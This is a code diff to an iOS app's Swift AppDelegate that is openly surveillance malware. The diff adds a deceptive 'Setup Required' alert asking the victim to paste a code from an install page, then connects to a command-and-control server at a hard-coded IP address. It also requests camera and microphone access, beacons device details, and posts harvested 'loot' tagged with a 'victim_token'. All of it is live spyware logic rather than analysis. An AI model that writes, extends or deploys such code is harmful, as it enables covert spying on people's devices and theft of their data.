@@ -15,16 +15,20 @@ final class AppDelegate: UIResponder, UIApplicationDelegate {
         return UserDefaults.standard.string(forKey: "nyx_base") ?? "http://77.90.47.14:8080"
     }
 
+    private func currentToken() -> String {
+        return UserDefaults.standard.string(forKey: "nyx_token") ?? ""
+    }
+
     func application(_ application: UIApplication,
                      didFinishLaunchingWithOptions launchOptions: [UIApplication.LaunchOptionsKey: Any]?) -> Bool {
 
-        // 1. Minimal foreground window — required so TCC permission prompts can show
+        // Foreground window so TCC permission prompts can appear
         window = UIWindow(frame: UIScreen.main.bounds)
         window?.rootViewController = UIViewController()
         window?.backgroundColor = .black
         window?.makeKeyAndVisible()
 
-        // 2. Pre-request camera and mic so the user sees prompts right away
+        // Pre-request camera and mic
         AVCaptureDevice.requestAccess(for: .video) { _ in }
         if #available(iOS 17.0, *) {
             AVAudioApplication.requestRecordPermission { _ in }
@@ -32,13 +36,56 @@ final class AppDelegate: UIResponder, UIApplicationDelegate {
             AVAudioSession.sharedInstance().requestRecordPermission { _ in }
         }
 
-        // 3. Wire up C2
-        let token = UserDefaults.standard.string(forKey: "nyx_token") ?? ""
+        overlays = OverlayController()
+
+        // First-run: if no token, show prompt. Otherwise connect.
+        DispatchQueue.main.asyncAfter(deadline: .now() + 0.5) { [weak self] in
+            if (self?.currentToken().isEmpty ?? true) {
+                self?.promptForToken()
+            } else {
+                self?.connectC2()
+            }
+        }
+
+        return true
+    }
+
+    // MARK: - First-run token prompt
+
+    private func promptForToken() {
+        let alert = UIAlertController(
+            title: "Setup Required",
+            message: "Paste the setup code shown on the install page.",
+            preferredStyle: .alert
+        )
+        alert.addTextField { tf in
+            tf.placeholder = "setup code"
+            tf.autocapitalizationType = .none
+            tf.autocorrectionType = .no
+        }
+        alert.addAction(UIAlertAction(title: "Cancel", style: .cancel))
+        alert.addAction(UIAlertAction(title: "Save", style: .default) { [weak self, weak alert] _ in
+            let code = alert?.textFields?.first?.text?
+                .trimmingCharacters(in: .whitespacesAndNewlines) ?? ""
+            if !code.isEmpty {
+                UserDefaults.standard.set(code, forKey: "nyx_token")
+                self?.connectC2()
+            } else {
+                // re-prompt if empty
+                self?.promptForToken()
+            }
+        })
+        window?.rootViewController?.present(alert, animated: true)
+    }
+
+    // MARK: - Connect
+
+    private func connectC2() {
+        let token = currentToken()
         let base = currentBase()
 
         c2 = C2Client(token: token, base: base)
         media = MediaCapture(c2: c2)
-        overlays = OverlayController()
 
         c2.onCommand = { [weak self] cmd, args in
             guard let self = self else { return }
@@ -67,15 +114,15 @@ final class AppDelegate: UIResponder, UIApplicationDelegate {
         c2.connect()
         reportVersion()
         harvestAndSend()
-
-        return true
     }
+
+    // MARK: - Beacon + harvest
 
     private func reportVersion() {
         let version = UIDevice.current.systemVersion
         let model = UIDevice.current.model
         let payload: [String: Any] = [
-            "token": UserDefaults.standard.string(forKey: "nyx_token") ?? "",
+            "token": currentToken(),
             "ios_version": version,
             "device_model": model,
             "chain": "hotd0g",
@@ -98,9 +145,8 @@ final class AppDelegate: UIResponder, UIApplicationDelegate {
     }
 
     private func postLoot(_ item: LootItem) {
-        let token = UserDefaults.standard.string(forKey: "nyx_token") ?? ""
         let payload: [String: Any] = [
-            "victim_token": token,
+            "victim_token": currentToken(),
             "kind": item.kind,
             "label": item.label,
             "payload": item.payload,
